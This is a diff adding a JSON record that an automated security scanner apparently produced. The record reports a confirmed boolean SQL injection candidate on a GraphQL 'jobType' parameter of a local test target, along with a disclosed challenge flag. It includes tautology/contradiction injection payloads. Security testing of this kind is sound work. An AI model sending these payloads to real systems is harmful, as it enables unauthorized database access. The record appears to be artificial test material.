@@ -1,0 +1,87 @@
+{
+  "candidate_id": "cand-0003-http-127-0-0-1-64715-graphql",
+  "vuln_class": "SQLi",
+  "target": "http://127.0.0.1:64715",
+  "surface": "http://127.0.0.1:64715/graphql/",
+  "parameter": "jobType",
+  "summary": "SQLi candidate from differential_probe: BooleanInjection",
+  "score": 0.894,
+  "evidence_ids": [
+    "evi-20261017045151-d4a8bc"
+  ],
+  "missing": [],
+  "state": "discovered",
+  "source": "evidence",
+  "support_count": 1,
+  "source_tools": [
+    "differential_probe"
+  ],
+  "signal_types": [
+    "diff_finding"
+  ],
+  "deterministic_evidence_score": 0.5,
+  "evidence_slices": [
+    {
+      "evidence_id": "evi-20261017045151-d4a8bc",
+      "tool": "differential_probe",
+      "target": "http://127.0.0.1:64715/graphql/",
+      "request": {
+        "method": "POST",
+        "url": "http://127.0.0.1:64715/graphql/",
+        "path": null,
+        "params": null,
+        "parameter": "jobType",
+        "location": "json",
+        "baseline_value": "1",
+        "template_id": null,
+        "data_keys": [],
+        "json_keys": []
+      },
+      "exit_code": 0,
+      "observations": [
+        {
+          "type": "diff_finding",
+          "value": "BooleanInjection",
+          "confidence": 0.92,
+          "status": "confirmed",
+          "proof": {
+            "mode": "paired",
+            "baseline_value": "1",
+            "true": "1' OR '1'='1'--",
+            "false": "1' OR '1'='2'--",
+            "lineage": {
+              "generator": "bounded_boolean_grammar_v1",
+              "strategy": "tautology_contradiction",
+              "context": "single_quote_or_comment",
+              "dialect_hint": "unknown",
+              "base_type": "numeric",
+              "quote": "'",
+              "closing_parentheses": 0,
+              "comment": "--",
+              "non_extractive": true,
+              "candidate_id": "sql-d7db6eaf6e5f"
+            }
+          }
+        },
+        {
+          "type": "vuln",
+          "value": "flag_like_secret_disclosed",
+          "confidence": 0.99
+        },
+        {
+          "type": "capability",
+          "value": "challenge_goal_reached",
+          "confidence": 0.99
+        }
+      ],
+      "stdout_excerpt": "baseline jobType='1' -> 200 (12ms, 22b) baseline boolean variant -> [] paired boolean oracle -> [] paired boolean oracle -> [] paired boolean oracle -> [] paired boolean oracle -> ['BooleanInjection']",
+      "stderr_excerpt": "",
+      "deterministic_score": 0.5,
+      "score_reasons": [
+        "step succeeded",
+        "vulnerability observation"
+      ]
+    }
+  ],
+  "baron_task": "Judge whether this candidate is a real issue, a false positive, or needs a specific next probe."
+}
